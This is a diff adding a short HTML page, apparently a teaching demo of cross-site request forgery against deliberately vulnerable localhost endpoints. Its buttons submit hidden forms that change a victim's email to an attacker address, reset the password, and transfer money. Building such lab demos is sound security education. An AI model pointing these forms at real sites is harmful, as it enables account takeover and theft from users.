@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html>
+<body>
+
+<h2>CSRF attack demo</h2>
+
+<button onclick="document.getElementById('emailForm').submit()">Change Email</button>
+<button onclick="document.getElementById('passwordForm').submit()">Change Password</button>
+<button onclick="document.getElementById('transferForm').submit()">Transfer Money</button>
+
+<form id="emailForm" action="http://localhost:8080/csrf/change-email-vuln" method="POST">
+    <input type="hidden" name="email" value="hacker@mail.com">
+</form>
+
+<form id="passwordForm" action="http://localhost:8080/csrf/change-password-vuln" method="POST">
+    <input type="hidden" name="newPassword" value="hacked123">
+</form>
+
+<form id="transferForm" action="http://localhost:8080/csrf/transfer-vuln" method="POST">
+    <input type="hidden" name="amount" value="500">
+</form>
+
+</body>
+</html>
